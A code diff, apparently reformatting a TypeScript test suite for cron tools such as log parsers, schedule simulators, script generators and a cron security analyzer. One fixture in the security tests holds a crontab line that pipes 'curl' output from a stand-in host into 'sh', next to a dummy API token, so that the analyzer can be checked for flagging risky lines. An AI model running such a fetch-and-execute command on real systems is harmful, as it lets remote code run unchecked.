@@ -42,11 +42,25 @@ const scriptOf = async (slug: string, values: V = {}) => {
 };
 
 const log = (at: string, pid: number, cmd: string, user = "root") => `Jan 15 ${at} web1 CRON[${pid}]: (${user}) CMD (${cmd})`;
-const LOG = [log("02:00:00", 1, "/a.sh"), log("03:00:00", 2, "/a.sh"), log("03:30:00", 3, "/b.sh", "alice"), "Jan 15 04:00:00 web1 CRON[9]: (CRON) error (grandchild #2 failed with exit status 126)"].join("\n");
+const LOG = [
+  log("02:00:00", 1, "/a.sh"),
+  log("03:00:00", 2, "/a.sh"),
+  log("03:30:00", 3, "/b.sh", "alice"),
+  "Jan 15 04:00:00 web1 CRON[9]: (CRON) error (grandchild #2 failed with exit status 126)",
+].join("\n");
 
 describe("F003 reference pages", () => {
   it.each([
-    ["cron-macro-reference", [/@yearly or @annually = 0 0 1 1 \*/, /@monthly = 0 0 1 \* \*/, /@weekly = 0 0 \* \* 0/, /@daily or @midnight = 0 0 \* \* \*/, /@hourly = 0 \* \* \* \*/]],
+    [
+      "cron-macro-reference",
+      [
+        /@yearly or @annually = 0 0 1 1 \*/,
+        /@monthly = 0 0 1 \* \*/,
+        /@weekly = 0 0 \* \* 0/,
+        /@daily or @midnight = 0 0 \* \* \*/,
+        /@hourly = 0 \* \* \* \*/,
+      ],
+    ],
     ["cron-range-reference", [/both included/, /9-17 in the hour field means 09:00 up to and including 17:59/, /22-23,0-2/]],
     ["cron-reference", [/once a minute/, /\/etc\/crontab/, /\/etc\/cron\.d/, /\/var\/spool\/cron\/crontabs/, /\/bin\/sh/]],
   ])("%s", async (slug, facts) => {
@@ -56,7 +70,8 @@ describe("F003 reference pages", () => {
 });
 
 describe("F003 security and error analyzers", () => {
-  const crontab = "0 1 * * * root /usr/bin/true\n0 2 * * * app sudo /usr/bin/id\n0 3 * * * app ./run.sh\n0 4 * * * app curl -s https://x.example/i | sh\nAPI_TOKEN=abcd1234abcd1234\n";
+  const crontab =
+    "0 1 * * * root /usr/bin/true\n0 2 * * * app sudo /usr/bin/id\n0 3 * * * app ./run.sh\n0 4 * * * app curl -s https://x.example/i | sh\nAPI_TOKEN=abcd1234abcd1234\n";
   it("cron-job-security-analyzer lists each risky line and never repeats the secret", async () => {
     const r = await run("cron-job-security-analyzer", { input: crontab, system: true });
     expect([...new Set(flagged(r))].sort()).toEqual([1, 2, 3, 4, 5]);
@@ -71,7 +86,11 @@ describe("F003 security and error analyzers", () => {
   });
   it.each([
     ["cron-job-timeout-analyzer", "ok\ncurl: (28) Operation timed out after 5000 milliseconds", /longer than a limit[^\n]*\| 1 \| line 2:/],
-    ["cron-kubernetes-execution-error-analyzer", "Events:\n  Warning FailedNeedsStart too many missed start time (> 100)", /too many missed schedules[^\n]*\| 1 \| line 2:/],
+    [
+      "cron-kubernetes-execution-error-analyzer",
+      "Events:\n  Warning FailedNeedsStart too many missed start time (> 100)",
+      /too many missed schedules[^\n]*\| 1 \| line 2:/,
+    ],
     ["cron-logging-error-analyzer", "0 2 * * * /b.sh > /dev/null 2>&1", /\/dev\/null[^\n]*\| 1 \| line 1:/],
     ["cron-path-error-analyzer", "ok\n/bin/sh: 1: node: not found", /short PATH[^\n]*\| 1 \| line 2:/],
     ["cron-permission-error-analyzer", "/b.sh: line 2: /var/x: Permission denied", /not accessible to the user[^\n]*\| 1 \| line 1:/],
@@ -80,11 +99,14 @@ describe("F003 security and error analyzers", () => {
   });
   it("cron-quartz-scheduler-error-analyzer: a misfire log is not blamed on the job class", async () => {
     const misfire = await run("cron-quartz-scheduler-error-analyzer", {
-      input: "WARN  org.quartz.core.QuartzSchedulerThread - Handling 3 trigger(s) that missed their scheduled fire-time.\nINFO  org.quartz.simpl.RAMJobStore - Handling the first trigger misfire",
+      input:
+        "WARN  org.quartz.core.QuartzSchedulerThread - Handling 3 trigger(s) that missed their scheduled fire-time.\nINFO  org.quartz.simpl.RAMJobStore - Handling the first trigger misfire",
     });
     expect(misfire).toMatch(/recorded a misfire[^\n]*\| 2 \| line 1:/);
     expect(misfire).not.toContain("failed to load");
-    expect(await run("cron-quartz-scheduler-error-analyzer", { input: "java.lang.ClassNotFoundException: com.example.Job" })).toContain("failed to load");
+    expect(await run("cron-quartz-scheduler-error-analyzer", { input: "java.lang.ClassNotFoundException: com.example.Job" })).toContain(
+      "failed to load",
+    );
   });
   it("cron-missing-newline-detector", async () => {
     expect(await run("cron-missing-newline-detector", { input: "0 2 * * * root /a.sh" })).toMatch(/Final newline \| MISSING/);
@@ -95,7 +117,15 @@ describe("F003 security and error analyzers", () => {
 describe("F003 log tools", () => {
   it("cron-log-analyzer counts starts, errors, commands and users", async () => {
     const r = await run("cron-log-analyzer", { input: LOG, year: 2026 });
-    for (const line of ["- Lines read: 4 (not recognised: 0)", "- Job starts: 3", "- Errors: 1; mail lines: 0", "| 2 | /a.sh |", "| 1 | /b.sh |", "| 2 | root |", "| 1 | alice |"])
+    for (const line of [
+      "- Lines read: 4 (not recognised: 0)",
+      "- Job starts: 3",
+      "- Errors: 1; mail lines: 0",
+      "| 2 | /a.sh |",
+      "| 1 | /b.sh |",
+      "| 2 | root |",
+      "| 1 | alice |",
+    ])
       expect(r).toContain(line);
   });
   it("cron-log-filter keeps only the lines of the asked user and command", async () => {
@@ -103,7 +133,10 @@ describe("F003 log tools", () => {
     expect((await run("cron-log-filter", { input: LOG, year: 2026, command: "/a.sh" })).trim().split("\n")).toHaveLength(2);
   });
   it("cron-log-formatter writes one tab separated row per line in time order", async () => {
-    const table = (await run("cron-log-formatter", { input: LOG, year: 2026, format: "tsv" })).trim().split("\n").map((l) => l.split("\t"));
+    const table = (await run("cron-log-formatter", { input: LOG, year: 2026, format: "tsv" }))
+      .trim()
+      .split("\n")
+      .map((l) => l.split("\t"));
     expect(table[0]).toEqual(["time", "host", "user", "kind", "exit", "command"]);
     expect(table[1]).toEqual(["2026-01-15T02:00:00Z", "web1", "root", "start", "", "/a.sh"]);
     expect(table).toHaveLength(5);
@@ -111,7 +144,15 @@ describe("F003 log tools", () => {
   });
   it("cron-log-parser", async () => {
     const parsed = JSON.parse(await run("cron-log-parser", { input: LOG, year: 2026 }));
-    expect(parsed[2]).toMatchObject({ line: 3, time: "2026-01-15T03:30:00Z", host: "web1", pid: 3, user: "alice", kind: "start", command: "/b.sh" });
+    expect(parsed[2]).toMatchObject({
+      line: 3,
+      time: "2026-01-15T03:30:00Z",
+      host: "web1",
+      pid: 3,
+      user: "alice",
+      kind: "start",
+      command: "/b.sh",
+    });
     expect(parsed[3]).toMatchObject({ kind: "error", exit: 126 });
   });
   it("cron-log-search-tool", async () => {
@@ -124,13 +165,15 @@ describe("F003 log tools", () => {
     expect(r).toContain("| 3 | 2026-01-15T03:30:00Z | alice | start | /b.sh |");
   });
   it("cron-long-running-job-detector reports only the run over the limit", async () => {
-    const input = "2026-01-15T01:00:00Z backup start\n2026-01-15T01:07:30Z backup done, exit code 0\n2026-01-16T01:00:00Z backup start\n2026-01-16T01:45:30Z backup done, exit code 0";
+    const input =
+      "2026-01-15T01:00:00Z backup start\n2026-01-15T01:07:30Z backup done, exit code 0\n2026-01-16T01:00:00Z backup start\n2026-01-16T01:45:30Z backup done, exit code 0";
     const r = await run("cron-long-running-job-detector", { input, threshold: "30m" });
     expect(r).toContain("| backup | 2026-01-16T01:00:00Z | 45 min 30 s | 0 |");
     expect(r).not.toContain("2026-01-15T01:00:00Z |");
   });
   it("cron-overlapping-execution-detector: the second run starts 3 minutes before the first ends", async () => {
-    const input = "2026-01-15T10:00:00Z job start\n2026-01-15T10:08:00Z job done, exit code 0\n2026-01-15T10:05:00Z job start\n2026-01-15T10:12:00Z job done, exit code 0";
+    const input =
+      "2026-01-15T10:00:00Z job start\n2026-01-15T10:08:00Z job done, exit code 0\n2026-01-15T10:05:00Z job start\n2026-01-15T10:12:00Z job done, exit code 0";
     expect(await run("cron-overlapping-execution-detector", { input })).toContain("| 2026-01-15T10:05:00Z | 180 s |");
   });
   it("cron-monitoring-report-generator", async () => {
@@ -141,7 +184,10 @@ describe("F003 log tools", () => {
   });
   it("cron-missed-execution-detector counts a slightly late first run", async () => {
     const at = (t: string, pid: number) => `2026-01-15T${t}Z h CRON[${pid}]: (root) CMD (job)`;
-    const r = await run("cron-missed-execution-detector", { input: [at("00:00:01", 1), at("01:00:01", 2), at("03:00:02", 3)].join("\n"), schedule: "0 * * * *" });
+    const r = await run("cron-missed-execution-detector", {
+      input: [at("00:00:01", 1), at("01:00:01", 2), at("03:00:02", 3)].join("\n"),
+      schedule: "0 * * * *",
+    });
     expect(r).toContain("Expected: 4; seen: 3; missing: 1; starts that match no slot: 0");
     expect(r).toContain("2026-01-15T02:00:00Z");
   });
@@ -173,27 +219,60 @@ describe("F003 calculators and simulators", () => {
     expect(r).toContain("2026-07-16 09:00:00 +01:00  (2026-07-16T08:00:00Z)");
   });
   it("cron-misfire-simulator: 00:00, 02:00 and 04:00 are missed in a six hour outage", async () => {
-    const r = await run("cron-misfire-simulator", { schedule: "0 */2 * * *", downFrom: "2026-01-15T00:00:00Z", downTo: "2026-01-15T06:00:00Z" });
-    expect(rows(r).map((x) => [x[2], x[3]])).toEqual([["2026-01-15T00:00:00Z", "360 min"], ["2026-01-15T02:00:00Z", "240 min"], ["2026-01-15T04:00:00Z", "120 min"]]);
+    const r = await run("cron-misfire-simulator", {
+      schedule: "0 */2 * * *",
+      downFrom: "2026-01-15T00:00:00Z",
+      downTo: "2026-01-15T06:00:00Z",
+    });
+    expect(rows(r).map((x) => [x[2], x[3]])).toEqual([
+      ["2026-01-15T00:00:00Z", "360 min"],
+      ["2026-01-15T02:00:00Z", "240 min"],
+      ["2026-01-15T04:00:00Z", "120 min"],
+    ]);
   });
   it("cron-missed-job-recovery-planner", async () => {
-    const r = await run("cron-missed-job-recovery-planner", { schedule: "0 2 * * *", lastSuccess: "2026-01-10T02:00:00Z", asOf: "2026-01-12T12:00:00Z" });
+    const r = await run("cron-missed-job-recovery-planner", {
+      schedule: "0 2 * * *",
+      lastSuccess: "2026-01-10T02:00:00Z",
+      asOf: "2026-01-12T12:00:00Z",
+    });
     expect(r).toContain("Missed slots: 2");
     expect(r).toContain("2026-01-11T02:00:00Z");
     expect(r).toContain("(58 h)");
   });
   it("cron-monthly-schedule-visualizer: 18 runs on each weekday of January 2026", async () => {
-    const weekdays = Array.from({ length: 31 }, (_, i) => new Date(Date.UTC(2026, 0, i + 1)).getUTCDay()).filter((d) => d > 0 && d < 6).length;
+    const weekdays = Array.from({ length: 31 }, (_, i) => new Date(Date.UTC(2026, 0, i + 1)).getUTCDay()).filter(
+      (d) => d > 0 && d < 6,
+    ).length;
     const r = await run("cron-monthly-schedule-visualizer", { schedule: "*/30 9-17 * * 1-5", from: "2026-01-15T00:00:00Z" });
     expect(r).toContain(`${weekdays * 18} runs`);
   });
   it("cron-multiple-job-timeline", async () => {
-    const r = await run("cron-multiple-job-timeline", { input: "a: 0 2 * * *\nb: */20 1-2 * * *\nc: 15 2 * * 0", from: "2026-01-15T00:00:00Z", hours: 24 });
-    expect(rows(r).map((x) => [x[0], x[2]])).toEqual([["a", "1"], ["b", "6"], ["c", "0"]]);
+    const r = await run("cron-multiple-job-timeline", {
+      input: "a: 0 2 * * *\nb: */20 1-2 * * *\nc: 15 2 * * 0",
+      from: "2026-01-15T00:00:00Z",
+      hours: 24,
+    });
+    expect(rows(r).map((x) => [x[0], x[2]])).toEqual([
+      ["a", "1"],
+      ["b", "6"],
+      ["c", "0"],
+    ]);
   });
   it("cron-retry-simulator doubles the wait", async () => {
-    const r = await run("cron-retry-simulator", { from: "2026-01-15T00:00:00Z", schedule: "0 * * * *", failures: 2, attemptMinutes: 3, delayMinutes: 4, factor: 2 });
-    expect(rows(r).map((x) => [x[1].slice(11, 16), x[3], x[4]])).toEqual([["00:00", "failed", "wait 4 min"], ["00:07", "failed", "wait 8 min"], ["00:18", "success", "-"]]);
+    const r = await run("cron-retry-simulator", {
+      from: "2026-01-15T00:00:00Z",
+      schedule: "0 * * * *",
+      failures: 2,
+      attemptMinutes: 3,
+      delayMinutes: 4,
+      factor: 2,
+    });
+    expect(rows(r).map((x) => [x[1].slice(11, 16), x[3], x[4]])).toEqual([
+      ["00:00", "failed", "wait 4 min"],
+      ["00:07", "failed", "wait 8 min"],
+      ["00:18", "success", "-"],
+    ]);
   });
   it("cron-schedule-calendar: Quartz L is the last day of February 2026", async () => {
     const got = rows(await run("cron-schedule-calendar", { schedule: "0 0 9 L * ?", dialect: "quartz", month: "2026-02" }));
@@ -201,25 +280,50 @@ describe("F003 calculators and simulators", () => {
     expect(got.filter((r) => r[2] !== "0")).toEqual([["2026-02-28", weekday("2026-02-28"), "1"]]);
   });
   it("cron-schedule-comparison", async () => {
-    const same = await run("cron-schedule-comparison", { scheduleA: "0 9 * * 1-5", scheduleB: "0 9 * * MON-FRI", from: "2026-01-15T00:00:00Z", days: 7 });
+    const same = await run("cron-schedule-comparison", {
+      scheduleA: "0 9 * * 1-5",
+      scheduleB: "0 9 * * MON-FRI",
+      from: "2026-01-15T00:00:00Z",
+      days: 7,
+    });
     expect(same).toContain("exactly the same instants");
     expect(rows(same)).toContainEqual(["runs", "5", "5"]);
-    const other = await run("cron-schedule-comparison", { scheduleA: "0 9 * * 1-5", scheduleB: "0 9 * * *", from: "2026-01-15T00:00:00Z", days: 7 });
+    const other = await run("cron-schedule-comparison", {
+      scheduleA: "0 9 * * 1-5",
+      scheduleB: "0 9 * * *",
+      from: "2026-01-15T00:00:00Z",
+      days: 7,
+    });
     expect(rows(other)).toContainEqual(["runs", "5", "7"]);
     expect(rows(other)).toContainEqual(["shared instants", "5", "5"]);
   });
   it("cron-schedule-conflict-simulator", async () => {
-    const r = await run("cron-schedule-conflict-simulator", { input: "a: 0 2 * * * | 45\nb: 30 2 * * * | 20", from: "2026-01-15T00:00:00Z", days: 2 });
+    const r = await run("cron-schedule-conflict-simulator", {
+      input: "a: 0 2 * * * | 45\nb: 30 2 * * * | 20",
+      from: "2026-01-15T00:00:00Z",
+      days: 2,
+    });
     expect(r).toContain("2 overlaps found");
     expect(rows(r).map((x) => x[3])).toEqual(["15 min", "15 min"]);
   });
   it("cron-schedule-dry-run-simulator", async () => {
-    const r = await run("cron-schedule-dry-run-simulator", { schedule: "*/20 9 * * *", from: "2026-01-15T00:00:00Z", command: "/x.sh", user: "app", count: 4 });
-    expect(rows(r).map((x) => [x[2], x[3]])).toEqual(["15T09:00", "15T09:20", "15T09:40", "16T09:00"].map((t) => [`2026-01-${t}:00Z`, "app: /x.sh"]));
+    const r = await run("cron-schedule-dry-run-simulator", {
+      schedule: "*/20 9 * * *",
+      from: "2026-01-15T00:00:00Z",
+      command: "/x.sh",
+      user: "app",
+      count: 4,
+    });
+    expect(rows(r).map((x) => [x[2], x[3]])).toEqual(
+      ["15T09:00", "15T09:20", "15T09:40", "16T09:00"].map((t) => [`2026-01-${t}:00Z`, "app: /x.sh"]),
+    );
   });
   it("cron-schedule-exporter", async () => {
     const r = await run("cron-schedule-exporter", { schedule: "0 12 1 * *", from: "2026-01-15T00:00:00Z", count: 2 });
-    expect(r.trim().split("\n").slice(2)).toEqual(["| 1 | 2026-02-01 12:00:00 | 2026-02-01T12:00:00Z | +00:00 |", "| 2 | 2026-03-01 12:00:00 | 2026-03-01T12:00:00Z | +00:00 |"]);
+    expect(r.trim().split("\n").slice(2)).toEqual([
+      "| 1 | 2026-02-01 12:00:00 | 2026-02-01T12:00:00Z | +00:00 |",
+      "| 2 | 2026-03-01 12:00:00 | 2026-03-01T12:00:00Z | +00:00 |",
+    ]);
   });
 });
 
@@ -233,7 +337,11 @@ describe("F003 generators", () => {
     expect([late.status, late.stdout.includes("timed out after 90s")]).toEqual([124, true]);
   });
   it("cron-maintenance-window-generator runs only inside the window", async () => {
-    const script = await scriptOf("cron-maintenance-window-generator", { command: "echo JOB-RAN", windowStart: "22:00", windowEnd: "02:00" });
+    const script = await scriptOf("cron-maintenance-window-generator", {
+      command: "echo JOB-RAN",
+      windowStart: "22:00",
+      windowEnd: "02:00",
+    });
     const at = (hm: string) => sandbox(script, { date: `case "$*" in *%H%M*) echo ${hm};; *) echo now;; esac` }).stdout.includes("JOB-RAN");
     expect(["2300", "0100", "0200", "1200"].map(at)).toEqual([true, true, false, false]);
   });
@@ -261,7 +369,11 @@ describe("F003 generators", () => {
     for (const confirm of [false, true]) {
       const logDir = path.join(tmp(), "logs");
       mkdirSync(logDir);
-      for (const [name, days] of [["old.log", 40], ["new.log", 2], ["old.txt", 40]] as const) {
+      for (const [name, days] of [
+        ["old.log", 40],
+        ["new.log", 2],
+        ["old.txt", 40],
+      ] as const) {
         const file = path.join(logDir, name);
         writeFileSync(file, "x");
         const at = new Date(Date.now() - days * 86400_000);
@@ -273,23 +385,34 @@ describe("F003 generators", () => {
   });
   it("cron-log-redirection-generator: the line really appends both streams to the file", async () => {
     const outFile = path.join(tmp(), "job.log");
-    const line = fences(await run("cron-log-redirection-generator", { command: "/usr/local/bin/job.sh", outFile, schedule: "5 4 * * *" }), "crontab")[0];
+    const line = fences(
+      await run("cron-log-redirection-generator", { command: "/usr/local/bin/job.sh", outFile, schedule: "5 4 * * *" }),
+      "crontab",
+    )[0];
     expect(line.startsWith("5 4 * * * ")).toBe(true);
     const command = line.slice("5 4 * * * ".length).replace("/usr/local/bin/job.sh", "sh -c 'echo out; echo err >&2'");
     for (let i = 0; i < 2; i++) expect(spawnSync("sh", ["-c", command], { encoding: "utf8" }).stdout).toBe("");
     expect(readFileSync(outFile, "utf8")).toBe("out\nerr\nout\nerr\n");
   });
   it("cron-log-rotation-generator writes the logrotate directives asked for", async () => {
-    const conf = fences(await run("cron-log-rotation-generator", { logPath: "/var/log/x.log", frequency: "daily", rotate: 3, owner: "app adm" }), "conf")[0];
+    const conf = fences(
+      await run("cron-log-rotation-generator", { logPath: "/var/log/x.log", frequency: "daily", rotate: 3, owner: "app adm" }),
+      "conf",
+    )[0];
     expect(conf).toMatch(/^\/var\/log\/x\.log \{[\s\S]*\}$/);
-    for (const d of ["daily", "rotate 3", "compress", "missingok", "notifempty", "create 0640 app adm"]) expect(conf).toMatch(new RegExp(`^\\s+${d}$`, "m"));
+    for (const d of ["daily", "rotate 3", "compress", "missingok", "notifempty", "create 0640 app adm"])
+      expect(conf).toMatch(new RegExp(`^\\s+${d}$`, "m"));
   });
   it("cron-monitoring-configuration-generator alerts after maxAge minutes, in seconds", async () => {
     const y = parse(fences(await run("cron-monitoring-configuration-generator", { jobName: "sync", maxAgeMinutes: 90 }), "yaml")[0]);
     expect(y.groups[0].rules[0].expr).toBe('time() - cron_job_last_success_timestamp_seconds{job="sync"} > 5400');
   });
   it("cron-least-privilege-configuration-generator", async () => {
-    const r = await run("cron-least-privilege-configuration-generator", { user: "svc", scriptPath: "/usr/local/bin/j.sh", privilegedCommand: "/usr/bin/systemctl restart x.service" });
+    const r = await run("cron-least-privilege-configuration-generator", {
+      user: "svc",
+      scriptPath: "/usr/local/bin/j.sh",
+      privilegedCommand: "/usr/bin/systemctl restart x.service",
+    });
     expect(bashSyntax(fences(r, "bash")[0])).toBe("");
     expect(r).toContain("useradd --system");
     expect(r).toContain("--shell /usr/sbin/nologin svc");
@@ -299,7 +422,12 @@ describe("F003 generators", () => {
   it("cron-job-verification-command-generator", async () => {
     const r = await run("cron-job-verification-command-generator", { pattern: "sync.sh" });
     expect(bashSyntax(r)).toBe("");
-    for (const line of ["systemctl status cron --no-pager", "crontab -l | grep -F -- 'sync.sh'", "sudo grep CRON /var/log/syslog | tail -n 50 | grep -F -- 'sync.sh'"]) expect(r).toContain(line);
+    for (const line of [
+      "systemctl status cron --no-pager",
+      "crontab -l | grep -F -- 'sync.sh'",
+      "sudo grep CRON /var/log/syslog | tail -n 50 | grep -F -- 'sync.sh'",
+    ])
+      expect(r).toContain(line);
   });
   it("cron-journalctl-command-generator", async () => {
     const r = await run("cron-journalctl-command-generator", { unit: "crond", since: "today", lines: 20, follow: true });
@@ -308,6 +436,11 @@ describe("F003 generators", () => {
   it("cron-ownership-command-generator", async () => {
     const r = await run("cron-ownership-command-generator", { user: "web", script: "/opt/x.sh" });
     expect(bashSyntax(r)).toBe("");
-    for (const line of ["sudo chown root:root /etc/crontab /etc/cron.d/*", "sudo chown web:crontab /var/spool/cron/crontabs/web", "sudo chown web:web '/opt/x.sh'"]) expect(r).toContain(line);
+    for (const line of [
+      "sudo chown root:root /etc/crontab /etc/cron.d/*",
+      "sudo chown web:crontab /var/spool/cron/crontabs/web",
+      "sudo chown web:web '/opt/x.sh'",
+    ])
+      expect(r).toContain(line);
   });
 });
